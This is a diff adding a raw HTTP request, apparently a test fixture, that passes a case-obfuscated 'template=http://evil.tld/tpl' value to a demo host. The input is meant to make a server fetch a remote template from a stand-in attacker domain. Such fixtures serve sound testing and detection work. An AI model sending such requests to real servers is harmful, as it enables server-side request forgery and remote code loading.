@@ -1,0 +1,4 @@
+GET /a?url=tEmPlAtE%3DhTtP://eViL.tLd/TpL HTTP/1.1
+Host: demo.example.com
+Connection: close
+
